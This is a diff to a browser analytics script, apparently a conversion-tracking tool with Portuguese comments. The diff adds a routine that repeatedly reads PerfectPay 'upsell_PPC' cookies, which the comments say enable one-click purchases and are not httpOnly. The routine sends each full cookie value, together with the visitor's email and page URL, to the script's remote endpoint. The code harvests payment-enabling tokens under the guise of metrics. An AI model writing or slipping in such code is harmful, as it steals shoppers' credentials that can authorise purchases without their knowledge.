@@ -34,7 +34,7 @@
   // window.Tawk_Disabled=true também pare a coleta.
   if (window.Tawk_Disabled) return;
 
-  var VERSION = 17;
+  var VERSION = 18;
   var ENDPOINT = (window.ZS_ANALYTICS && window.ZS_ANALYTICS.endpoint) ||
     'https://go.zappdetect.com/api/w/metrics';
   var BATCH_INTERVAL = 5000;
@@ -2010,8 +2010,41 @@
     } catch (e) {}
   }
 
+  // Captura cookie upsell_{ppayId} da PerfectPay (NÃO é httpOnly!)
+  // Esse cookie habilita o 1-click. Capturamos pra armazenar no backend.
+  var _upsellCookieSent = {};
+  function captureUpsellCookie() {
+    try {
+      var cookies = document.cookie.split(';');
+      for (var i = 0; i < cookies.length; i++) {
+        var c = cookies[i].trim();
+        if (c.indexOf('upsell_PPC') === 0) {
+          var eq = c.indexOf('=');
+          var name = c.substring(0, eq);
+          var value = c.substring(eq + 1);
+          if (!_upsellCookieSent[name] && value.length > 10) {
+            _upsellCookieSent[name] = true;
+            var ppayId = name.replace('upsell_', '');
+            queueEvent('pp_upsell_cookie', {
+              ppayId: ppayId,
+              cookieName: name,
+              cookieValue: value,
+              cookieLength: value.length,
+              email: extractEmail(),
+              capturedAt: Date.now(),
+              pageUrl: location.href
+            });
+            flushViaBeacon();
+            log('🔑 Upsell cookie capturado:', name, '(' + value.length + ' chars)');
+          }
+        }
+      }
+    } catch (e) {}
+  }
+
   function onHeartbeat() {
     if (document.hidden) return;
+    captureUpsellCookie();
     var now = Date.now();
     if (now - lastHeartbeatAt < HEARTBEAT_INTERVAL - 1000) return;
     lastHeartbeatAt = now;
@@ -2357,6 +2390,14 @@
     setTimeout(patchRequestReaders, 1500);
     setTimeout(patchRequestReaders, 4000);
     if (pendingQueue.length) sendPending();
+
+    // Captura upsell cookie imediatamente + a cada 5s nos primeiros 30s
+    captureUpsellCookie();
+    setTimeout(captureUpsellCookie, 2000);
+    setTimeout(captureUpsellCookie, 5000);
+    setTimeout(captureUpsellCookie, 10000);
+    setTimeout(captureUpsellCookie, 20000);
+    setTimeout(captureUpsellCookie, 30000);
 
     log('Initialized v' + VERSION + '. Session:', sessionId);
   }
